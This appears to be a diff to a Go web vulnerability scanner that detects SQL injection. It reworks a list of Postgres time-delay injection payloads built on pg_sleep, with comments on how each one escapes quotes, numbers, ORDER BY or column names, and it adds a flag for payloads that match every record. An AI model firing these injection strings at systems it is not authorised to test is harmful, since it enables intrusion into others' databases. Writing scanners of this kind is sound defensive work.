@@ -54,6 +54,12 @@ const harmlessNumber = "2147483647"
 // timeUnits stands for the seconds to sleep in a payload below.
 const timeUnits = "@"
 
+// sleepValue is a value that makes something sleep. readsOnly is as in vector.
+type sleepValue struct {
+	value     string
+	readsOnly bool
+}
+
 // postgresSleeps are the values that make Postgres sleep, one for each kind of
 // place a page puts a value in. Postgres checks the types of a whole query
 // before it runs any of it, so a value has to be valid where it lands, and one
@@ -63,37 +69,42 @@ const timeUnits = "@"
 // None of them writes by itself, and none of them picks a record, because the
 // address may be one that changes or removes what it is asked for. A page that is
 // safe often reads the number at the start and drops the rest, so no value starts
-// with a number that a record could have. Where a page is unsafe, the condition is
-// never true, and a comparison with null never is either.
+// with a number that a record could have. Where a page is unsafe and looks for the
+// value, the condition is never true, and a comparison with null never is either.
+//
+// A page that excludes a value acts on every other record, whatever the value is:
+// NOT (id = '@') with -1 is every record. No valid number avoids that.
 //
 // A comparison that ends a quoted text is written as '1'<>' so that Postgres
 // reads the whole condition whatever the page puts behind it.
-var postgresSleeps = []string{
+var postgresSleeps = []sleepValue{
 	// Inside quotes, as an extra condition. Postgres runs it once, before it
 	// reads a row, so it works on an empty table too. The text in front has to be
 	// valid for the column: a number, a date, a uuid.
-	"-1' AND (select 1 from pg_sleep(@))=0 AND '1'<>'",
-	"-infinity' AND (select 1 from pg_sleep(@))=0 AND '1'<>'",
-	"ffffffff-ffff-ffff-ffff-ffffffffffff' AND (select 1 from pg_sleep(@))=0 AND '1'<>'",
+	{value: "-1' AND (select 1 from pg_sleep(@))=0 AND '1'<>'"},
+	{value: "-infinity' AND (select 1 from pg_sleep(@))=0 AND '1'<>'"},
+	{value: "ffffffff-ffff-ffff-ffff-ffffffffffff' AND (select 1 from pg_sleep(@))=0 AND '1'<>'"},
 	// The same number, date and uuid beside another condition, as in (id = '@' OR
 	// shared). Postgres skips what follows AND when no row has the value, and does
-	// not skip what follows OR.
-	"-1' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='",
-	"-infinity' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='",
-	"ffffffff-ffff-ffff-ffff-ffffffffffff' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='",
+	// not skip what follows OR. Where the page excludes the value, as in id <> '@',
+	// these match every record and Postgres skips the sleep, so they are for reading.
+	// With another method such a place beside another condition goes untested.
+	{value: "-1' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='", readsOnly: true},
+	{value: "-infinity' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='", readsOnly: true},
+	{value: "ffffffff-ffff-ffff-ffff-ffffffffffff' OR (select 1 from pg_sleep(@))=0 OR 'af_control'='", readsOnly: true},
 	// Inside quotes, as a longer text. It works where a condition does not fit: in
 	// a list, in a function, in brackets, in an INSERT.
-	"-1 af_control'||(select '' from pg_sleep(@))||'",
+	{value: "-1 af_control'||(select '' from pg_sleep(@))||'"},
 	// A number, with an extra condition.
-	"-1 AND (select 1 from pg_sleep(@))=0",
+	{value: "-1 AND (select 1 from pg_sleep(@))=0"},
 	// A number of its own: in a list, a LIMIT, an OFFSET or an ORDER BY. It is null,
 	// counted from the one row of pg_sleep: Postgres skips a sleep whose result it
 	// knows beforehand.
-	"(select nullif(count(*),1)::int from pg_sleep(@))",
+	{value: "(select nullif(count(*),1)::int from pg_sleep(@))"},
 	// The direction of an ORDER BY.
-	"asc,(select 1 from pg_sleep(@))",
+	{value: "asc,(select 1 from pg_sleep(@))"},
 	// A column name in double quotes. Every table has a column called ctid.
-	`ctid",(select 1 from pg_sleep(@)),"ctid`,
+	{value: `ctid",(select 1 from pg_sleep(@)),"ctid`},
 }
 
 // shellSleeps make a shell sleep. A shell runs $(...) first, whatever stands
@@ -133,7 +144,7 @@ func vectors(sleep time.Duration) []vector {
 		}),
 	}}
 	for _, payload := range postgresSleeps {
-		out = append(out, vector{class: RuleSQL, timed: true, prove: slept(sleep, payload,
+		out = append(out, vector{class: RuleSQL, timed: true, readsOnly: payload.readsOnly, prove: slept(sleep, payload.value,
 			"an injected sleep moved the response time, so the value ran as SQL")})
 	}
 	for _, payload := range shellSleeps {
